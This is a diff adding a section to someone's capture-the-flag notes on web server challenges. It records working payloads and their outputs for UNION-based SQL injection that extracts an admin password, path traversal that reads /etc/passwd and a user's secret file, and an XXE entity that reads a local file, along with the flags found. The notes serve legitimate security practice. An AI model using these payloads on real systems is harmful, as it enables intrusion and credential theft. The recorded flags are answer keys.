@@ -299,6 +299,55 @@ created html page containing post form to endpoint
 -> flag: FLAG{csrf_4ct10n_forg3d_e5d72f35}
 
 
+-- WEB SERVER --
+SQL INJECTION
+Use union to add data from other table, but needs same amount of columns
+-> Put 0 in integer columns id and price, but username in name column
+-> input: ' UNION select 0, password, 0 from users where username="admin" --
+-> output: {
+    "id": 0,
+    "name": "CTF{uni0n_b4s3d_sqli_f0r_the_win}",
+    "price": 0
+  },...
+
+-> flag: CTF{uni0n_b4s3d_sqli_f0r_the_win}
+
+SSRF
+tried bruteforcing http://localhost:{port} but no success yet
+
+PATH TRAVERSAL
+Go up the directories to find users, then go in user directory:
+-> ../../../../etc/passwd
+-> returns: 
+root:x:0:0:root:/root:/bin/bash
+daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
+www-data:x:33:33:www-data:/var/www:/usr/sbin/nologin
+ctfuser:x:1001:1001:CTF User:/home/ctfuser:/bin/bash
+
+-> ../../../../home/ctfuser/.secret
+-> returns:
+SSH Key backup – DO NOT SHARE
+Flag: CTF{d0t_d0t_sl4sh_all_th3_w4y}
+
+-> flag: CTF{d0t_d0t_sl4sh_all_th3_w4y}
+
+XXE INJECTION
+find a file, try different option, flag.txt works
+
+-> xlm:
+<?xml version="1.0"?>
+<!DOCTYPE foo [ <!ENTITY xxe SYSTEM "file:///flag.txt"> ] >
+<foo>&xxe;</foo>
+
+-> response:
+{
+  "root": "Flag: CTF{xml_3xt3rn4l_3nt1ty_l34k3d}\nClassification: TOP SECRET"
+}
+
+-> flag: CTF{xml_3xt3rn4l_3nt1ty_l34k3d}
+
+
+
 
 
 
